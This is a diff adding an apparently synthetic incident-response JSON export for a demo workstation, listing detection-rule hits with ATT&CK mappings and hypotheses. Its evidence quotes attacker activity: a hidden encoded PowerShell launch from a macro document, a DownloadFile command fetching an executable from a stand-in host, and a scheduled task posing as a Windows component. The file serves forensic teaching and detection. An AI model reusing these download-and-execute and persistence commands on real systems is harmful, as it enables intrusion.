@@ -1,0 +1,196 @@
+{
+  "export_schema": "summary_v3",
+  "tool_name": "IR_Collect",
+  "tool_version": "0.24.2",
+  "generated_at": "2026-11-18T09:00:00Z",
+  "evidence_digest": "12e1b5fa9b5c5db3e7a17b63550a3c22163f758475a998fc21117aaf07c19213",
+  "host": "WKSTN-DEMO-01",
+  "analysis_mode": "facts_only",
+  "fact_count": 16,
+  "fact_source_counts": {
+    "EventLog:Security": 4,
+    "EventLog:PowerShell": 1,
+    "Prefetch": 2,
+    "BAM": 2,
+    "ShimCache": 1,
+    "Amcache": 2,
+    "USN": 3,
+    "ScheduledTask": 1
+  },
+  "entity_type_counts": {
+    "Path": 6,
+    "Hash": 2,
+    "User": 2,
+    "IP": 1,
+    "AppId": 0
+  },
+  "guided_hunt": {
+    "rule_matches": [
+      {
+        "id": "GH-OFFICE-CHILD-001",
+        "title": "Office application started a script interpreter",
+        "severity": "High",
+        "attack_tactic": "Execution",
+        "attack_technique_id": "T1204.002",
+        "attack_technique_name": "User Execution: Malicious File",
+        "summary": "WINWORD.EXE was the parent of powershell.exe shortly after a macro-enabled document was written to Downloads.",
+        "evidence": [
+          "2026-11-18T01:12:05Z | USN/FileCreate | path=C:\\Users\\alice\\Downloads\\Invoice_8841.docm",
+          "2026-11-18T01:12:40Z | EventLog:Security/4688 | parent=C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE child=C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe cmdline=\"powershell.exe -nop -w hidden -enc SQBFAFgA...\" user=DEMO\\alice"
+        ],
+        "fact_ids": [
+          "wk-usn-1",
+          "wk-sec-4688-1"
+        ],
+        "suggested_hypothesis_id": "GH-HYP-PHISH-EXEC"
+      },
+      {
+        "id": "GH-PS-ENC-001",
+        "title": "Encoded PowerShell command that downloads a file",
+        "severity": "High",
+        "attack_tactic": "Execution",
+        "attack_technique_id": "T1059.001",
+        "attack_technique_name": "Command and Scripting Interpreter: PowerShell",
+        "summary": "An encoded PowerShell command ran; script block logging recorded a file download from an external host.",
+        "evidence": [
+          "2026-11-18T01:12:41Z | EventLog:PowerShell/4104 | script=(New-Object Net.WebClient).DownloadFile('http://cdn-update.invalid/u/updsvc.exe', \"$env:APPDATA\\Microsoft\\Network\\updsvc.exe\")",
+          "2026-11-18T01:12:47Z | USN/FileCreate | path=C:\\Users\\alice\\AppData\\Roaming\\Microsoft\\Network\\updsvc.exe"
+        ],
+        "fact_ids": [
+          "wk-ps-4104-1",
+          "wk-usn-2"
+        ],
+        "suggested_hypothesis_id": "GH-HYP-PHISH-EXEC"
+      },
+      {
+        "id": "GH-EXEC-SUSPATH-001",
+        "title": "Execution from a user-writable path",
+        "severity": "Medium",
+        "attack_tactic": "Execution",
+        "attack_technique_id": "T1204",
+        "attack_technique_name": "User Execution",
+        "summary": "Two executables ran from under the user profile.",
+        "evidence": [
+          "2026-11-18T01:12:51Z | Prefetch | path=C:\\Users\\alice\\AppData\\Roaming\\Microsoft\\Network\\updsvc.exe run_count=1",
+          "2026-11-18T01:12:51Z | Amcache | path=C:\\Users\\alice\\AppData\\Roaming\\Microsoft\\Network\\updsvc.exe publisher=(none) sha1=5df7e547af1609c6abf134cb4429c7c9cf822b15",
+          "2026-11-18T01:12:51Z | BAM/Executed | path=C:\\Users\\alice\\AppData\\Roaming\\Microsoft\\Network\\updsvc.exe user=DEMO\\alice",
+          "2026-10-27T08:03:12Z | Amcache | path=C:\\Users\\alice\\AppData\\Local\\Microsoft\\Teams\\current\\Teams.exe publisher=Microsoft Corporation sha1=764d02dd8bd3a32f78e5daf5f4a6243251af1a2f",
+          "2026-11-18T08:41:09Z | BAM/Executed | path=C:\\Users\\alice\\AppData\\Local\\Microsoft\\Teams\\current\\Teams.exe user=DEMO\\alice"
+        ],
+        "fact_ids": [
+          "wk-pf-1",
+          "wk-amc-2",
+          "wk-bam-1",
+          "wk-amc-1",
+          "wk-bam-2"
+        ],
+        "suggested_hypothesis_id": "GH-HYP-EXEC-SUSPATH"
+      },
+      {
+        "id": "GH-TASK-001",
+        "title": "Scheduled task created that runs from a user profile",
+        "severity": "High",
+        "attack_tactic": "Persistence",
+        "attack_technique_id": "T1053.005",
+        "attack_technique_name": "Scheduled Task/Job: Scheduled Task",
+        "summary": "A logon-triggered scheduled task was registered for the downloaded executable.",
+        "evidence": [
+          "2026-11-18T01:13:30Z | EventLog:Security/4698 | task=\\Microsoft\\Windows\\NetSync\\Updater user=DEMO\\alice",
+          "2026-11-18T01:13:30Z | ScheduledTask | task=\\Microsoft\\Windows\\NetSync\\Updater trigger=AtLogon action=C:\\Users\\alice\\AppData\\Roaming\\Microsoft\\Network\\updsvc.exe"
+        ],
+        "fact_ids": [
+          "wk-sec-4698-1",
+          "wk-task-1"
+        ],
+        "suggested_hypothesis_id": "GH-HYP-TASK"
+      },
+      {
+        "id": "GH-CRED-EXPLICIT-001",
+        "title": "Explicit credentials used toward another host",
+        "severity": "Medium",
+        "attack_tactic": "Lateral Movement",
+        "attack_technique_id": "T1078.002",
+        "attack_technique_name": "Valid Accounts: Domain Accounts",
+        "summary": "A process in the alice session used the svc_backup account against SRV-DEMO-02.",
+        "evidence": [
+          "2026-11-18T04:27:09Z | EventLog:Security/4648 | subject=DEMO\\alice target_account=DEMO\\svc_backup target_server=SRV-DEMO-02 process=C:\\Users\\alice\\AppData\\Roaming\\Microsoft\\Network\\updsvc.exe"
+        ],
+        "fact_ids": [
+          "wk-sec-4648-1"
+        ],
+        "suggested_hypothesis_id": "GH-HYP-LATERAL"
+      }
+    ],
+    "hypothesis_templates": [
+      {
+        "id": "GH-HYP-PHISH-EXEC",
+        "title": "Document-borne initial execution",
+        "question": "Did the opened document start the download and execution chain?",
+        "why": "Office child processes and script downloads are common initial-access patterns, but also occur in legitimate automation."
+      },
+      {
+        "id": "GH-HYP-EXEC-SUSPATH",
+        "title": "Execution from user-writable locations",
+        "question": "Is each executable under the user profile expected software?",
+        "why": "Many legitimate per-user applications install under AppData."
+      },
+      {
+        "id": "GH-HYP-TASK",
+        "title": "Scheduled task persistence",
+        "question": "Was the task created by an administrator or software installer?",
+        "why": "Task names can imitate Windows components."
+      },
+      {
+        "id": "GH-HYP-LATERAL",
+        "title": "Lateral movement with a service account",
+        "question": "Is svc_backup expected to be used from this workstation?",
+        "why": "Service accounts are usually used from servers, not user workstations."
+      }
+    ]
+  },
+  "parser_notes": [
+    "EventLog:Security: Structured event records were observed.",
+    "EventLog:PowerShell: Script block logging (4104) records were observed.",
+    "Prefetch: Execution facts were observed."
+  ],
+  "load_warnings": [
+    "SRUM: database was locked during collection; network usage facts are unavailable."
+  ],
+  "evidence": [
+    {
+      "relative_path": "WKSTN-DEMO-01/Security.evtx",
+      "sha256": "86ed2c74e04ae6e41916c4cc7dd66db0a22169d729d30972c03fb0341ecf07ae",
+      "synthetic": true
+    },
+    {
+      "relative_path": "WKSTN-DEMO-01/Microsoft-Windows-PowerShell%4Operational.evtx",
+      "sha256": "73a37164b1969586d8abe2340d703d9c07e0db3ead7a51b378918c28ecc51d51",
+      "synthetic": true
+    },
+    {
+      "relative_path": "WKSTN-DEMO-01/Prefetch/UPDSVC.EXE-1A2B3C4D.pf",
+      "sha256": "4ae114cb5e133dd8b651e680b24a0a51b84d285976387bc158358b7972cfdbc5",
+      "synthetic": true
+    },
+    {
+      "relative_path": "WKSTN-DEMO-01/SYSTEM",
+      "sha256": "1a5c9f9329693feffdd50172883dd5a50b7b475a889aace1cf38462e24644b84",
+      "synthetic": true
+    },
+    {
+      "relative_path": "WKSTN-DEMO-01/NTUSER.DAT",
+      "sha256": "68fd2e13c39d3dfa1b309e3ad6dda41345ca52d39ad7efd5dc527c7928ab0491",
+      "synthetic": true
+    },
+    {
+      "relative_path": "WKSTN-DEMO-01/Amcache.hve",
+      "sha256": "b0232878377ccec89e453af49b46b23cc534aaece750335733c5a708b113e9e9",
+      "synthetic": true
+    },
+    {
+      "relative_path": "WKSTN-DEMO-01/$J",
+      "sha256": "bc884e541afb9fffb8c72bdd2ecfad2ad61ea35a5e13b857e8afba0eec50668d",
+      "synthetic": true
+    }
+  ]
+}
